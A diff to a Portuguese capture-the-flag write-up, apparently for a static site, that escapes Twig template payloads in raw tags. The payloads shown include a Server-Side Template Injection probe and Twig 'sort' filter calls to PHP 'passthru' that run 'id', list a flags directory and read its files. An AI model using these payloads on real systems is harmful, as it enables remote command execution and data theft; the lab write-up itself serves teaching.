@@ -305,7 +305,7 @@ No painel administrativo encontrei o `/update_profile.php`, que permitia atualiz
 Resolvi testar uma expressão típica de **Server-Side Template Injection (SSTI)**:
 
 ~~~twig
-{{7*7}}
+{% raw %}{{7*7}}{% endraw %}
 ~~~
 
 Enviei o valor no parâmetro `fname`. Depois de salvar e voltar ao dashboard, a página exibiu:
@@ -319,7 +319,7 @@ A aplicação interpretou a expressão dentro do template, em vez de exibir os c
 Como a versão do Twig era vulnerável, tentei usar o filtro `sort` para chamar a função PHP `passthru`:
 
 ~~~twig
-{{['id','']|sort('passthru')}}
+{% raw %}{{['id','']|sort('passthru')}}{% endraw %}
 ~~~
 
 A lógica é esta:
@@ -351,7 +351,7 @@ Agora, com a execução de comandos, pude investigar o diretório pelo sistema d
 Primeiro listei o conteúdo:
 
 ~~~twig
-{{['ls -la flags','']|sort('passthru')}}
+{% raw %}{{['ls -la flags','']|sort('passthru')}}{% endraw %}
 ~~~
 
 Encontrei:
@@ -363,7 +363,7 @@ Encontrei:
 Em seguida, li os arquivos `.txt`:
 
 ~~~twig
-{{['cat flags/*.txt','']|sort('passthru')}}
+{% raw %}{{['cat flags/*.txt','']|sort('passthru')}}{% endraw %}
 ~~~
 
 O conteúdo apareceu na saudação do dashboard:
